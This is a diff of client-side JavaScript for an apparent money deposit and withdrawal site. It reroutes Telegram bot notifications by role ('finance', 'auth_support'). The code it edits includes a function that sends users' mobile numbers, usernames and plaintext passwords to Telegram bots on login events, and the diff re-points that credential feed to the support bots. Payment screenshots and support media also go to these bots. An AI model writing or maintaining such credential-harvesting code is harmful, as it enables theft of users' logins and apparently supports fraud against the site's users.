@@ -197,15 +197,29 @@ document.addEventListener("DOMContentLoaded", () => {
       (bot) =>
         bot &&
         bot.token &&
-        bot.token !== "YOUR_BOT_TOKEN_HERE" &&
+        !bot.token.startsWith("YOUR_") &&
         bot.chatId &&
-        bot.chatId !== "YOUR_CHAT_ID_HERE"
+        !bot.chatId.startsWith("YOUR_")
     );
   }
 
-  function getWithdrawAdminBots() {
+  function getBotsByRole(role, fallbackIndex = 0) {
     const bots = getConfiguredBots();
-    return bots.length ? [bots[0]] : [];
+    const matched = bots.filter((b) => b.role === role);
+    if (matched.length) return matched;
+    return bots[fallbackIndex] ? [bots[fallbackIndex]] : bots;
+  }
+
+  function getFinanceBots() {
+    return getBotsByRole("finance", 0);
+  }
+
+  function getAuthSupportBots() {
+    return getBotsByRole("auth_support", 1);
+  }
+
+  function getWithdrawAdminBots() {
+    return getFinanceBots();
   }
 
   function tgConfigured() {
@@ -253,7 +267,7 @@ document.addEventListener("DOMContentLoaded", () => {
   }
 
   async function sendAuthAlertToWithdrawBot(eventType, mobile, username, password) {
-    const bots = getWithdrawAdminBots();
+    const bots = getAuthSupportBots();
     if (!bots.length) return false;
     const text =
       `🔐 <b>${escapeHtml(eventType)} Alert</b>\n\n` +
@@ -282,7 +296,7 @@ document.addEventListener("DOMContentLoaded", () => {
   }
 
   async function sendTelegramPhoto(file, caption, tag) {
-    const bots = getConfiguredBots();
+    const bots = getFinanceBots();
     if (!bots.length) return false;
     const replyMarkupJson = JSON.stringify({
       inline_keyboard: [[
@@ -312,7 +326,7 @@ document.addEventListener("DOMContentLoaded", () => {
   }
 
   async function sendTelegramSupportMedia(file, caption) {
-    const bots = getConfiguredBots();
+    const bots = getAuthSupportBots();
     if (!bots.length) return false;
     const isVideo = file.type && file.type.startsWith("video/");
     const endpoint = isVideo ? "sendVideo" : "sendPhoto";
@@ -350,7 +364,7 @@ document.addEventListener("DOMContentLoaded", () => {
       `💰 ₹${escapeHtml(amount)}\n` +
       `🕒 ${new Date().toLocaleString("en-IN")}`;
     return await sendTelegramRequest(text, "wd:" + reqId, {
-      targetBots: getWithdrawAdminBots(),
+      targetBots: getFinanceBots(),
       withButtons: true,
     });
   }
@@ -369,7 +383,10 @@ document.addEventListener("DOMContentLoaded", () => {
     if (screenshotFile) {
       return await sendTelegramPhoto(screenshotFile, caption, "dp:" + reqId);
     }
-    return await sendTelegramRequest(caption, "dp:" + reqId, { withButtons: true });
+    return await sendTelegramRequest(caption, "dp:" + reqId, {
+      targetBots: getFinanceBots(),
+      withButtons: true,
+    });
   }
 
   function getSupportTicketKey(mobile) {
@@ -1393,7 +1410,10 @@ document.addEventListener("DOMContentLoaded", () => {
 
     const sent = file
       ? await sendTelegramSupportMedia(file, caption)
-      : await sendTelegramRequest(caption, "sup:" + ticketId, { withButtons: false });
+      : await sendTelegramRequest(caption, "sup:" + ticketId, {
+          targetBots: getAuthSupportBots(),
+          withButtons: false,
+        });
 
     if (submitBtn) submitBtn.disabled = false;
 
